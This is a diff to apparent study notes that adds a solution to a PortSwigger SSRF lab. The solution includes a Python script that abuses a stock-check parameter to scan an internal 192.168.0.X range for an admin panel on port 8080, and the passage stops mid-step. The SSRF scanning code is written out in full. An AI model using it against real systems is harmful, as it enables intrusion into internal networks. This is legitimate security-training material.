@@ -24,15 +24,53 @@
 ### Apprentice lab: [Basic SSRF against another back-end system](https://portswigger.net/web-security/ssrf/lab-basic-ssrf-against-backend-system)
 
 </summary>
-
-    https://chatgpt.com/share/f11e5ffc-be5b-4717-8dbf-2a9abfb807d3
-    `python3 -m venv .`
-    `source bin/activate`
-    `deactivate`
     
-
 ***This lab has a stock check feature which fetches data from an internal system. To solve the lab, use the stock check functionality to scan the internal `192.168.0.X` range for an admin interface on port 8080, then use it to delete the user `carlos`.***
 
 - Solution
+
+    1. Create a python virual environment
+    ```sh
+    1. python3 -m venv .
+    2. source bin/activate
+    ```
+
+    2. Scan the internal 192.168.0.X range for an admin interface on port 8080 (use [python script](https://chatgpt.com/share/f11e5ffc-be5b-4717-8dbf-2a9abfb807d3) below).
+    ```python
+    import requests
+
+    # Base configuration
+    url = "https://0a8000cb0428499681df99ab0010006c.web-security-academy.net/product/stock"
+    headers = {
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Cookie": "session=7bX4Nrzi0Q27kyqGvWqlQYzqhTc8WB7h",
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.6422.112 Safari/537.36",
+        "Sec-Fetch-Site": "same-origin",
+        "Sec-Fetch-Mode": "cors",
+        "Sec-Fetch-Dest": "empty",
+        "Accept": "*/*",
+        "Origin": "https://0a8000cb0428499681df99ab0010006c.web-security-academy.net",
+        "Referer": "https://0a8000cb0428499681df99ab0010006c.web-security-academy.net/product?productId=4",
+        "Accept-Encoding": "gzip, deflate, br",
+        "Accept-Language": "en-GB,en-US;q=0.9,en;q=0.8"
+    }
+
+    # Function to send requests
+    def scan_ip(ip):
+        data = f"stockApi=http://{ip}:8080/admin"
+        response = requests.post(url, headers=headers, data=data, verify=False)
+        if response.status_code == 200:
+            print(f"Connected to admin interface at {ip}:8080")
+            print("--------------------------------------------------------------------------------------")
+        else:
+            print(f"No admin interface at {ip}:8080")
+
+    # Main scanning loop
+    for i in range(1, 255):
+        ip_address = f"192.168.0.{i}"
+        scan_ip(ip_address)
+    ```
+
+    3. Intercept *Check stock* functionality, and change the `stockApi
 
 </details>
